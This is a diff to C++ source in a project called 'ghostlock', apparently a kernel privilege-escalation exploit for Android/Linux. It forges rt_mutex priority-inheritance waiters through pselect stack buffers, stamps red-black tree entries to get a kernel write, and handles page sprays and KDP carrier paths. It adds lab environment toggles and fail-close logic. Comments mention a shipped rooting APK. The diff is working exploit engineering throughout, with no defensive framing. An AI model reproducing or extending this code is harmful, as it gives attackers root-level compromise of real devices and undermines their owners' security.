@@ -422,7 +422,6 @@ namespace ghostlock::route {
          * waiter the walk must not be pointed at, so the route has to fail
          * instead of running the dance. */
         bool stamped = true;
-        bool anchor_ok = true;
 
         /* The `lock` word decides where the walk's rt_mutex tree lives, for
          * both waiter shapes -- the anchor is not a compact-only object. The
@@ -437,7 +436,11 @@ namespace ghostlock::route {
          * so the host can probe exactly what the walk used.
          * See docs/analysis/{payload-page-option2,select-noncompact-anchor}-plan.md. */
         uint64_t lock_word = session::g_exploit_session.heap.current.fake_lock;
-        if (const auto anchor_image = context->layout.lock_anchor_image) {
+        /* The KDP carrier insertion forces the prepared payload page: the
+         * write's value and parent live in that page, and the page-free path
+         * cannot carry them. The page's own fake lock is the walk's lock. */
+        if (const auto anchor_image = context->layout.lock_anchor_image;
+            anchor_image && !support::page_route_forced()) {
             /* Rotate the anchor per attempt. This lock object is NOT private
              * to us: the kernel enqueues waiters into it (rb_add_cached sets
              * lock->waiters.rb_leftmost), and those waiters live in a pselect
@@ -455,12 +458,32 @@ namespace ghostlock::route {
                 *anchor_image, context->layout.lock_anchor_bytes,
                 context->layout.lock_anchor_stride, attempt, &slot);
             if (anchored == 0) {
-                anchor_ok = false;
-            } else {
-                lock_word = anchored;
+                /* Consumption-site fail-close (2026-12-12): the caller must
+                 * fail the route. The pre-fix code kept going with the
+                 * page-free lock word (0), stamped a fake waiter whose lock
+                 * the walk cannot dereference, and oopsed at
+                 * rt_mutex_adjust_prio_chain+0x188. */
+                pr_error("pselect anchor unavailable; refusing the route "
+                         "before the dance\n");
+                return false;
             }
+            lock_word = anchored;
         }
 
+        /* Page dependence, for the record (measured 2026-12-02):
+         * This route's store is the [7] erase of the stack waiter's tree
+         * entry, so the lock's page supplies only a known, writable address.
+         * Its content matters only for the walk's safety ([6]'s BUG_ON reads
+         * lock->waiters.rb_leftmost; [9] reads lock->owner) and for the page
+         * waiter's pi node, which only the carrier insert's parking shape uses
+         * ([11]). The SELinux W1 verify therefore proves the WRITE, not page
+         * delivery: a page that was never reclaimed can verify as long as its
+         * foreign leftmost is benign. With an anchor this route needs no page
+         * at all; without one it still needs the spray, but only for the
+         * leaked address/value source -- the payload need not be delivered.
+         * The carrier insert is the only consumer of the page's CONTENTS; its
+         * delivery (SLUB discard of the freed mm slab) is retuned in
+         * util.cpp prepare_ctxs()/prepare_kernel_page(). */
         /* The tree entry is the write vehicle, and its stamp comes from the
          * same helper the compact encoder uses so the two cannot drift:
          *   pointer layouts -> {pc = value, right = 0, left = target}: the
@@ -513,13 +536,35 @@ namespace ghostlock::route {
              * reaching W2 attempt 1). Word->value mapping transcribed from the
              * session record and verified against the shipped
              * GhostLock-K-rootnull.apk binary. */
+            /* Lab lever (2026-12-02, QEMU): the "tree-entry parking" shape —
+             * the compact branch's comment block, tested as-is. The stack tree
+             * entry becomes an all-zero childless parking node, so the dequeue's
+             * erase takes its parent == NULL arm and clears the lock's waiter
+             * root; the payload stays armed on the page waiter's pi node
+             * (util.cpp), which the walk can then reach with the root NULL.
+             * Diagnostic; never set by the product. */
+            /* Gated to the page-forced route: W1's page-free write *is* the
+             * tree-entry stamp, so a global lever would zero W1's write too.
+             * Only the carrier insert (arm_page_route) takes the parking
+             * shape. Diagnostic; never set by the product. */
+            const bool tree_park = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_TREE_PARK");
+                return v != nullptr && v[0] == '1' &&
+                       support::page_route_forced();
+            }();
+            const bool pi_payload = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_PI_PAYLOAD");
+                return v != nullptr && v[0] == '1';
+            }();
             const memory::WaiterTreeStamp stamp =
-                    memory::waiter_tree_stamp(stamp_layout);
-            pr_info("[route] tree stamp pc=0x%llx right=0x%llx left=0x%llx target=0x%llx\n",
+                    tree_park ? memory::WaiterTreeStamp{}
+                              : memory::waiter_tree_stamp(stamp_layout);
+            pr_info("[route] tree stamp pc=0x%llx right=0x%llx left=0x%llx target=0x%llx%s\n",
                     static_cast<unsigned long long>(stamp.pc),
                     static_cast<unsigned long long>(stamp.right),
                     static_cast<unsigned long long>(stamp.left),
-                    static_cast<unsigned long long>(request->target));
+                    static_cast<unsigned long long>(request->target),
+                    tree_park ? " park=1" : "");
 
             struct pselect_waiter_word words[] = {
                 {2, stamp.pc, "tree_pc"},
@@ -528,9 +573,9 @@ namespace ghostlock::route {
                 /* PI side parks: build N carried the payload here instead (the
              * rt_mutex_dequeue_pi erase) and wrote nothing — see the note above.
              * Zeroes keep the pi node out of every erase and every descent. */
-                {5, 0, "pi_pc"},
-                {6, 0, "pi_right"},
-                {7, 0, "pi_left"},
+                {5, pi_payload ? stamp.pc : 0, "pi_pc"},
+                {6, pi_payload ? stamp.right : 0, "pi_right"},
+                {7, pi_payload ? stamp.left : 0, "pi_left"},
                 {8, ghostlock::profile::slide_init_task(), "task"},
                 {9, lock_word, "lock"},
                 /* waiter+0x40 is `int prio` on 5.10; 5.15/6.1 put `unsigned int
@@ -572,7 +617,8 @@ namespace ghostlock::route {
              * prio/deadline words are not load-bearing here: 6.6+ rewrites them
              * from the task on enqueue (waiter_update_prio()). */
             const bool anchor_present =
-                    context->layout.lock_anchor_image.has_value();
+                    context->layout.lock_anchor_image.has_value() &&
+                    !support::page_route_forced();
             const memory::WaiterTreeStamp tree_stamp =
                     anchor_present ? memory::waiter_tree_stamp(stamp_layout)
                                    : memory::WaiterTreeStamp{};
@@ -610,7 +656,7 @@ namespace ghostlock::route {
                            "note in pselect_put_waiter_word\n");
             }
         }
-        return stamped && anchor_ok;
+        return stamped;
     }
 } // namespace ghostlock::route
 
@@ -656,6 +702,9 @@ namespace ghostlock::route::select_stack {
              * spent; both make the fake waiter unsafe to walk. */
             return fail(34, ENOSPC);
         }
+        /* wake_on_pulse: let the consumer arm this timerfd after the pulse so
+         * the pselect returns at once instead of sleeping the full window. */
+        support::publish_route_wake_fd(block_fd());
         pr_info("pselect route setup shift=%d page=%016zx "
                 "fake_lock=%016zx fake_w0=%016zx fake_task=%016zx "
                 "in0=%016llx in3=%016llx out0=%016llx ex0=%016llx "
@@ -755,6 +804,11 @@ namespace ghostlock::route::select_stack {
                     exception_set.raw(), &timeout);
             }
             select_errno = errno;
+            /* Decisive split: the pselect return vs. the disarm's second PI
+             * walk that runs before "post-select" -- a route that never
+             * reaches this line is stuck inside the syscall. */
+            pr_info("pselect returned ret=%d errno=%d\n", select_result,
+                    select_errno);
             /* The consumer's call is still in the kernel and the walk reads the
              * stamped fd_set buffer out of THIS thread's stack. Everything below
              * writes over that stack, so close the sequence and wait it out. */
@@ -764,7 +818,8 @@ namespace ghostlock::route::select_stack {
              * below are the next syscalls to run over it, and a consumer
              * sched_setattr walking this thread's pi_blocked_on would read
              * whatever they leave. Clear the pointer first. */
-            if (route::route_needs_ghost_disarm(session::g_exploit_session.profile)) {
+            if (!support::lab_skip_disarm() &&
+                route::route_needs_ghost_disarm(session::g_exploit_session.profile)) {
                 int32_t disarm_errno = 0;
                 (void) support::ghost_disarm("attempt", &disarm_errno);
             }
